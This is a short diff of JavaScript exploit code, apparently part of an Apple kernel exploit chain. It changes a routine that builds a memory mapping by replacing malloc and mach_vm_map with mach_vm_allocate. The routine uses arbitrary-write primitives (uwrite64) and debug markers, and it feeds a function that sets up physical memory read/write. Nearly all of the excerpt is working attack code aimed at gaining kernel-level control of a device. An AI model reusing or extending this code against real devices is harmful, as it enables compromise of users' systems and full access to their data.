@@ -942,28 +942,23 @@
   }
   function create_physically_contiguous_mapping(port, address, size) {
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3031000000n); // "CPM01\0\0\0"
-    // Use malloc pages as backing (writable in MPD), then mach_vm_map for proper vm_map_entry
-    let alloc_size = size + PAGE_SIZE;
-    let raw_mem = malloc(alloc_size);
-    let surface_mem = (raw_mem + PAGE_SIZE - 1n) & ~(PAGE_SIZE - 1n); // page-align
-    memset_pattern8(surface_mem, get_bigint_addr(random_marker), size);
+    // Use vm_allocate for pc_address — writable in MPD with proper vm_map_entry
+    let alloc_address = new_bigint();
+    let kr = mach_vm_allocate(mach_task_self(), get_bigint_addr(alloc_address), size, VM_FLAGS_ANYWHERE);
+    if (kr != KERN_SUCCESS) {
+      LOG("[-] mach_vm_allocate for pc_address failed: " + kr.hex());
+      exit(0n);
+    }
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3032000000n); // "CPM02\0\0\0"
     let memory_object = new_bigint();
-    let kr = mach_make_memory_entry_64(mach_task_self(), get_bigint_addr(size), surface_mem, VM_PROT_DEFAULT, get_bigint_addr(memory_object), 0n);
+    kr = mach_make_memory_entry_64(mach_task_self(), get_bigint_addr(size), alloc_address, VM_PROT_DEFAULT, get_bigint_addr(memory_object), 0n);
     if (kr != KERN_SUCCESS) {
-      LOG("[-] mach_make_memory_entry_64 failed!!!");
+      LOG("[-] mach_make_memory_entry_64 failed: " + kr.hex());
       exit(0n);
     }
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3033000000n); // "CPM03\0\0\0"
-    let new_mapping_address = new_bigint();
-    kr = mach_vm_map(mach_task_self(), get_bigint_addr(new_mapping_address), size, 0n, VM_FLAGS_ANYWHERE | VM_FLAGS_RANDOM_ADDR, memory_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
-    if (kr != KERN_SUCCESS) {
-      LOG("[-] mach_vm_map for pc_address failed: " + kr.hex());
-      exit(0n);
-    }
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3034000000n); // "CPM04\0\0\0"
     uwrite64(port, memory_object);
-    uwrite64(address, new_mapping_address);
+    uwrite64(address, alloc_address);
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3035000000n); // "CPM05\0\0\0"
   }
   function initialize_physical_read_write(contiguous_mapping_size) {
